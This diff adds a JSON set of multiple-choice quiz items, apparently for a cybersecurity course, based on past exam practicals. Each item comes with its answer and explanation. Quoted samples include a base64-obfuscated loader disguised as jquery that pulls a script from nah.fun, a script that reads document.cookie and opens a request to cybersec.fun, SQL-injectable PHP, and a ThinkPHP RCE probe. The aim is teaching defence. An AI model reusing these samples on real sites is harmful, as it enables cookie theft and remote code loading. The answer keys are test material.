@@ -1,0 +1,257 @@
+[
+  {
+    "question": "Stage 1 (2020 source review): In 2020/pdo-mysql-cond.php, what vulnerability family is the practical asking you to find?",
+    "options": [
+      "SQL injection",
+      "Command injection",
+      "Cross-site request forgery",
+      "Server-side request forgery"
+    ],
+    "correctOption": "SQL injection",
+    "explaination": "The 2020 paper explicitly says that prepareCondition in pdo-mysql-cond.php contains a SQL injection vulnerability.",
+    "origin": "2020 Q3.b.ii; based mainly on 2020/2020.pdf and 2020/pdo-mysql-cond.php",
+    "codeLabel": "2020/pdo-mysql-cond.php",
+    "codeLanguage": "php",
+    "codeSnippet": "public function prepareCondition($field, $condition)\n{\n    $conds = [\n        'eq'   => \"{{field}} = ?\",\n        'from' => \"{{field}} >= ?\",\n        'to'   => \"{{field}} <= ?\",\n    ];\n    ...\n}\n\nprotected function _conditionHelper($text, $value, $field)\n{\n    $sql = $this->quoteInto($text, $value);\n    $sql = str_replace('{{field}}', $field, $sql);\n    return $sql;\n}"
+  },
+  {
+    "question": "Stage 2 (2020 source review): If $field can be attacker-controlled, which code pattern in 2020/pdo-mysql-cond.php is the clearest red flag?",
+    "options": [
+      "str_replace('{{field}}', $field, $sql)",
+      "(string)$condition",
+      "explode(',', $value)",
+      "return $query"
+    ],
+    "correctOption": "str_replace('{{field}}', $field, $sql)",
+    "explaination": "That line injects the field identifier into the SQL text after quoteInto() has handled only the value side. This is the source-level red flag when field names are not strictly controlled.",
+    "origin": "2020 Q3.b.ii; based on 2020/pdo-mysql-cond.php with source-code inference",
+    "codeLabel": "2020/pdo-mysql-cond.php",
+    "codeLanguage": "php",
+    "codeSnippet": "protected function _conditionHelper($text, $value, $field)\n{\n    $sql = $this->quoteInto($text, $value);\n    $sql = str_replace('{{field}}', $field, $sql);\n    return $sql;\n}"
+  },
+  {
+    "question": "Stage 2 (2020 source review): What is the safest fix for the risky dynamic-field pattern in 2020/pdo-mysql-cond.php?",
+    "options": [
+      "Whitelist valid column names server-side and map external names to fixed SQL identifiers before building the query.",
+      "HTML-escape $field before concatenating it into the SQL.",
+      "Base64-encode $field before concatenating it into the SQL.",
+      "Append another AND clause so injected conditions are harder to read."
+    ],
+    "correctOption": "Whitelist valid column names server-side and map external names to fixed SQL identifiers before building the query.",
+    "explaination": "Prepared statements are great for values, but SQL identifiers such as column names still need server-side allowlisting or hardcoded mapping.",
+    "origin": "2020 Q3.b.ii; based on 2020/pdo-mysql-cond.php plus standard SQLi mitigation knowledge",
+    "codeLabel": "2020/pdo-mysql-cond.php",
+    "codeLanguage": "php",
+    "codeSnippet": "protected function _conditionHelper($text, $value, $field)\n{\n    $sql = $this->quoteInto($text, $value);\n    $sql = str_replace('{{field}}', $field, $sql);\n    return $sql;\n}\n\n// Safer approach: map external names to a fixed allowlist of known columns"
+  },
+  {
+    "question": "Stage 1 (2021 source review): In 2021/db.php.html, which client-controlled form inputs most strongly suggest the backend might let the browser influence query structure?",
+    "options": [
+      "The hidden fields named select and from",
+      "The visible email and password inputs only",
+      "The inline CSS in the head section",
+      "The centered image on the page"
+    ],
+    "correctOption": "The hidden fields named select and from",
+    "explaination": "The HTML shows hidden parameters called select and from. If a backend trusted those values, the client would be influencing column or table selection.",
+    "origin": "2021 Q1.b.i / hidden DB source; based on 2021/db.php.html with source-code inference",
+    "codeLabel": "2021/db.php.html",
+    "codeLanguage": "html",
+    "codeSnippet": "<form name=\"login\" action=\"/hidden/db.php\" method=\"post\" accept-charset=\"utf-8\">\n  <input type=\"hidden\" name=\"select\" value=\"username\">\n  <input type=\"hidden\" name=\"from\" value=\"users\">\n  <input type=\"email\" name=\"email\" placeholder=\"name@cybersec.fun\">\n  <input type=\"password\" name=\"password\" placeholder=\"password\">\n</form>"
+  },
+  {
+    "question": "Stage 2 (2021 source review): If 2021/db.php.html's hidden select/from fields were trusted by the server, what is the best fix?",
+    "options": [
+      "Ignore client-supplied table or column selectors and hardcode or whitelist them on the server.",
+      "Move the hidden inputs below the password field.",
+      "Rename the hidden inputs to x and y.",
+      "Switch the form method from POST to GET."
+    ],
+    "correctOption": "Ignore client-supplied table or column selectors and hardcode or whitelist them on the server.",
+    "explaination": "Hidden inputs are still attacker-controlled inputs. Server-side query structure should be fixed or validated against a strict allowlist, not trusted because the field is hidden in HTML.",
+    "origin": "2021 hidden DB source; based on 2021/db.php.html with secure-design inference",
+    "codeLabel": "2021/db.php.html",
+    "codeLanguage": "html",
+    "codeSnippet": "<input type=\"hidden\" name=\"select\" value=\"username\">\n<input type=\"hidden\" name=\"from\" value=\"users\">\n\n<!-- Hidden inputs are still fully attacker-controlled from the browser side -->"
+  },
+  {
+    "question": "Stage 1 (2021 source review): In 2021/nah.fun.html, which browser-side data source is used to construct the malicious payload?",
+    "options": [
+      "document.cookie",
+      "localStorage['csrfToken']",
+      "navigator.userAgent",
+      "window.location.hash"
+    ],
+    "correctOption": "document.cookie",
+    "explaination": "The source literally starts by splitting document.cookie, then reshapes the result before passing it into atob().",
+    "origin": "2021 Q2.b.ii; based mainly on 2021/nah.fun.html",
+    "codeLabel": "2021/nah.fun.html",
+    "codeLanguage": "html",
+    "codeSnippet": "b=document.cookie.split('=')[1]+'=';\nif (/^17\\./.test('31.14.251.27')){b(b=b.slice(2))};\nb=b.slice(0,-2);\nopen('https://cybersec.fun/setup.cgi?'+atob(b));"
+  },
+  {
+    "question": "Stage 2 (2021 source review): What attack pattern is 2021/nah.fun.html using when it calls open('https://cybersec.fun/setup.cgi?'+atob(b))?",
+    "options": [
+      "It uses the visitor browser to send a forged request to a third-party endpoint.",
+      "It performs local file inclusion inside the same origin.",
+      "It upgrades a plain HTTP page to HTTPS with HSTS.",
+      "It does BGP hijacking from inside the browser."
+    ],
+    "correctOption": "It uses the visitor browser to send a forged request to a third-party endpoint.",
+    "explaination": "The page weaponizes the visitor browser to trigger an action against cybersec.fun. That is the practical shape of a CSRF-style attack against a third-party service.",
+    "origin": "2021 Q2.b.ii; based mainly on 2021/nah.fun.html with minimal course-knowledge fill",
+    "codeLabel": "2021/nah.fun.html",
+    "codeLanguage": "html",
+    "codeSnippet": "<script>\nb=document.cookie.split('=')[1]+'=';\nif (/^17\\./.test('31.14.251.27')){b(b=b.slice(2))};\nb=b.slice(0,-2);\n</script>\n<script>\nopen('https://cybersec.fun/setup.cgi?'+atob(b));\n</script>"
+  },
+  {
+    "question": "Stage 2 (2021 source review): Which server-side defense most directly stops the forged setup.cgi request from being accepted?",
+    "options": [
+      "Require a validated CSRF token for the state-changing action.",
+      "Add a larger image above the form.",
+      "Disable gzip compression on the response.",
+      "Expose the admin email address in the footer."
+    ],
+    "correctOption": "Require a validated CSRF token for the state-changing action.",
+    "explaination": "A per-request or per-session CSRF token is the standard source-code defense when a malicious page can otherwise cause the victim browser to submit a valid-looking action.",
+    "origin": "2021 Q2.b.ii; based on 2021/nah.fun.html plus standard CSRF defense knowledge",
+    "codeLabel": "2021/nah.fun.html",
+    "codeLanguage": "html",
+    "codeSnippet": "open('https://cybersec.fun/setup.cgi?'+atob(b));\n\n// If the target action accepts ambient cookies alone,\n// a CSRF token check is the direct server-side fix."
+  },
+  {
+    "question": "Stage 1 (2021 source review): Looking at 2021/jquery-v331.js, what is the most useful first step to understand the one-line script?",
+    "options": [
+      "Base64-decode the string stored in a using atob(a) or base64 -d.",
+      "Minify the file further to remove whitespace.",
+      "Replace every quote with a backtick.",
+      "Convert every variable name to uppercase."
+    ],
+    "correctOption": "Base64-decode the string stored in a using atob(a) or base64 -d.",
+    "explaination": "The source packs its next-stage script inside the base64 string assigned to a. The fastest way to understand it is to decode that string first.",
+    "origin": "2021 Q2.b.i; based mainly on 2021/jquery-v331.js and 2021/Answer.txt",
+    "codeLabel": "2021/jquery-v331.js",
+    "codeLanguage": "javascript",
+    "codeSnippet": "a=\"LyogZ29vZCBzdGFydCwga2VlcCBnb2luZy4uLiAqLwoKd2l0aCAoZG9jdW1lbnQpewogICAgdmFyIGU7CiAgICBlID0gY3JlYXRlRWxlbWVudCgnXHg3M1x4NjNceDcyXHg2OVx4NzBceDc0Jyk7CiAgICBlLnNldEF0dHJpYnV0ZSgnXHg3M1x4NzJceDYzJywnXHg2OFx4NzRceDc0XHg3MFx4NzNceDNhXHgyZlx4MmZceDZlXHg2MVx4NjhceDJlXHg2Nlx4NzVceDZlXHgyZlx4NzFceDMyXHg2Mlx4NjlceDJlXHg2YVx4NzMnKTsKICAgIGJvZHkuYXBwZW5kQ2hpbGQoZSk7Cn0K\";\n((b=atob(a),()=>1).__proto__.constructor(b))(delete b)"
+  },
+  {
+    "question": "Stage 2 (2021 source review): Once decoded, what does 2021/jquery-v331.js actually do?",
+    "options": [
+      "It injects a script element that loads https://nah.fun/q2bi.js.",
+      "It hashes every cookie and stores the hashes in localStorage.",
+      "It opens a WebSocket to localhost:22.",
+      "It rewrites the whole page into a login form."
+    ],
+    "correctOption": "It injects a script element that loads https://nah.fun/q2bi.js.",
+    "explaination": "The decoded payload creates a script tag and sets its src to https://nah.fun/q2bi.js, exactly as noted in the student answer.",
+    "origin": "2021 Q2.b.i; based mainly on 2021/jquery-v331.js and 2021/Answer.txt",
+    "codeLabel": "2021/jquery-v331.js (decoded)",
+    "codeLanguage": "javascript",
+    "codeSnippet": "/* good start, keep going... */\n\nwith (document){\n    var e;\n    e = createElement('script');\n    e.setAttribute('src','https://nah.fun/q2bi.js');\n    body.appendChild(e);\n}"
+  },
+  {
+    "question": "Stage 1 (2021 source review): What role does 2021/jquery-v331.js play in the attack chain?",
+    "options": [
+      "It is a loader or stager that fetches the next malicious script.",
+      "It is a parameterized SQL query helper.",
+      "It is a SameSite cookie defense shim.",
+      "It is a web server log scrubber."
+    ],
+    "correctOption": "It is a loader or stager that fetches the next malicious script.",
+    "explaination": "The decoded code does not complete the whole attack itself. Its immediate job is to pull in another remote script, which makes it a classic loader or stager.",
+    "origin": "2021 Q2.b.i; based mainly on 2021/jquery-v331.js and 2021/Answer.txt",
+    "codeLabel": "2021/jquery-v331.js (decoded)",
+    "codeLanguage": "javascript",
+    "codeSnippet": "with (document){\n    var e;\n    e = createElement('script');\n    e.setAttribute('src','https://nah.fun/q2bi.js');\n    body.appendChild(e);\n}"
+  },
+  {
+    "question": "Stage 1 (2020 network lab): In 2020/capture.txt, what technique most likely hides the service on 10.39.26.150?",
+    "options": [
+      "Port knocking",
+      "DNSSEC validation",
+      "HSTS preload",
+      "Blind SQL injection"
+    ],
+    "correctOption": "Port knocking",
+    "explaination": "The 2020 student notes repeatedly point to port knocking as the way the hidden service is exposed only after the right sequence of probes.",
+    "origin": "2020 Q1.b.ii; based mainly on 2020/Answer.txt plus 2020/capture.txt",
+    "codeLabel": "2020/capture.txt",
+    "codeLanguage": "text",
+    "codeSnippet": "2020-04-29 17:59:25.408706 IP 10.39.26.13:33694 > 10.39.26.150:80: Flags [S], length 0\n2020-04-29 17:59:30.361099 IP 10.39.26.13:47725 > 10.39.26.150:1352: Flags [S], length 0\n2020-04-29 17:59:32.329186 IP 10.39.26.13:47728 > 10.39.26.150:1352: Flags [S], length 0\n2020-04-29 17:59:35.781547 IP 10.39.26.13:33699 > 10.39.26.150:80: Flags [S], length 0\n2020-04-29 17:59:39.289298 IP 10.39.26.13:43387 > 10.39.26.150:80: Flags [S], length 0\n2020-04-29 17:59:39.289548 IP 10.39.26.150:80 > 10.39.26.13:43387: Flags [S.], length 0"
+  },
+  {
+    "question": "Stage 2 (2020 network lab): Which traffic pattern from 2020/capture.txt is the strongest clue that port knocking is being used?",
+    "options": [
+      "A run of SYN probes to 80, 1352, 1352, 80 that get resets before a later connection succeeds.",
+      "A single DNS query to an unregistered domain.",
+      "A GET request for /feedback.php returning 404.",
+      "Large downloads of images from a local web server."
+    ],
+    "correctOption": "A run of SYN probes to 80, 1352, 1352, 80 that get resets before a later connection succeeds.",
+    "explaination": "The 2020 answer specifically calls out a repeated knock sequence with resets, followed by a successful SYN-ACK, as the tell for port knocking.",
+    "origin": "2020 Q1.b.ii; based mainly on 2020/Answer.txt plus 2020/capture.txt",
+    "codeLabel": "2020/capture.txt",
+    "codeLanguage": "text",
+    "codeSnippet": "2020-04-29 17:59:25.408706 IP 10.39.26.13:33694 > 10.39.26.150:80: Flags [S], length 0\n2020-04-29 17:59:25.408789 IP 10.39.26.150:80 > 10.39.26.13:33694: Flags [R.], length 0\n2020-04-29 17:59:30.361099 IP 10.39.26.13:47725 > 10.39.26.150:1352: Flags [S], length 0\n2020-04-29 17:59:30.361100 IP 10.39.26.150:1352 > 10.39.26.13:47725: Flags [R.], length 0\n2020-04-29 17:59:32.329186 IP 10.39.26.13:47728 > 10.39.26.150:1352: Flags [S], length 0\n2020-04-29 17:59:35.781547 IP 10.39.26.13:33699 > 10.39.26.150:80: Flags [S], length 0\n2020-04-29 17:59:39.289548 IP 10.39.26.150:80 > 10.39.26.13:43387: Flags [S.], length 0"
+  },
+  {
+    "question": "Stage 1 (2020 domain lab): Which domain in 2020/domains.txt is the clearest typosquatted APT candidate?",
+    "options": [
+      "google-ana1ytics.com",
+      "accounts.google.it",
+      "mozilla.org",
+      "khanacademy.org"
+    ],
+    "correctOption": "google-ana1ytics.com",
+    "explaination": "The 2020 notes list google-ana1ytics.com among the suspicious attacker-controlled domains, and the name swaps an l for a 1 to mimic analytics.",
+    "origin": "2020 Q1.b.i; based mainly on 2020/Answer.txt plus 2020/domains.txt",
+    "codeLabel": "2020/domains.txt",
+    "codeLanguage": "text",
+    "codeSnippet": "a.doulbeclick.org\napple-iclouds.net\ngoogle-ana1ytics.com\nmicr0soft.org\nmicrosoftazuread-sso.com"
+  },
+  {
+    "question": "Stage 2 (2020 domain lab): Why is google-ana1ytics.com such a strong practical indicator of attacker infrastructure?",
+    "options": [
+      "It imitates a trusted brand with a one-character typo that blends into normal traffic.",
+      "It uses HTTPS, which only attackers use for command-and-control.",
+      "It is too short to be a legitimate domain.",
+      "It ends in .com, which no enterprise should trust."
+    ],
+    "correctOption": "It imitates a trusted brand with a one-character typo that blends into normal traffic.",
+    "explaination": "The 2020 notes emphasize that attacker domains should evade detection and look plausible. This one impersonates Google Analytics with a subtle 1-for-l substitution.",
+    "origin": "2020 Q1.b.i; based mainly on 2020/Answer.txt plus 2020/domains.txt",
+    "codeLabel": "2020/domains.txt",
+    "codeLanguage": "text",
+    "codeSnippet": "google-ana1ytics.com\naccounts.google.it\nmozilla.org\nkhanacademy.org"
+  },
+  {
+    "question": "Stage 1 (2021 log lab): In 2021/ssl-access.log, which log entry most clearly shows a ThinkPHP remote-code-execution probe?",
+    "options": [
+      "ID 9",
+      "ID 20",
+      "ID 41",
+      "ID 86"
+    ],
+    "correctOption": "ID 9",
+    "explaination": "The 2021 answer key explicitly flags ID 9 and links it to the well-known ThinkPHP invoke-function RCE pattern.",
+    "origin": "2021 Q2.a.i; based mainly on 2021/Answer.txt plus 2021/ssl-access.log",
+    "codeLabel": "2021/ssl-access.log",
+    "codeLanguage": "text",
+    "codeSnippet": "ID: 9 193.27.229.26 331.cybersec.fun - [25/Oct/2020:09:28:19 +0000] \"GET /index.php?s=/Index/\\\\think\\\\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=HelloThinkPHP21 HTTP/1.1\" 200 89 \"-\" \"Mozilla/5.0 (...)\""
+  },
+  {
+    "question": "Stage 2 (2021 log lab): Once you identify ID 9 as a dynamic-function-invocation probe, what server-side fix best matches the attack?",
+    "options": [
+      "Remove or patch endpoints that let user input select server-side function calls.",
+      "Add more PDF files so the probe is buried in normal traffic.",
+      "Rename the robots.txt file to robots2.txt.",
+      "Expose more framework version details for transparency."
+    ],
+    "correctOption": "Remove or patch endpoints that let user input select server-side function calls.",
+    "explaination": "ID 9 tries to invoke application functions through request parameters. The relevant fix is to patch or remove that dangerous dynamic invocation behavior at the source.",
+    "origin": "2021 Q2.a.i; based mainly on 2021/Answer.txt plus 2021/ssl-access.log",
+    "codeLabel": "2021/ssl-access.log",
+    "codeLanguage": "text",
+    "codeSnippet": "ID: 9 193.27.229.26 331.cybersec.fun - [25/Oct/2020:09:28:19 +0000] \"GET /index.php?s=/Index/\\\\think\\\\app/invokefunction&function=call_user_func_array&vars[0]=md5&vars[1][]=HelloThinkPHP21 HTTP/1.1\" 200 89 \"-\" \"Mozilla/5.0 (...)\"\n\n# User-controlled parameters are selecting server-side behavior directly."
+  }
+]
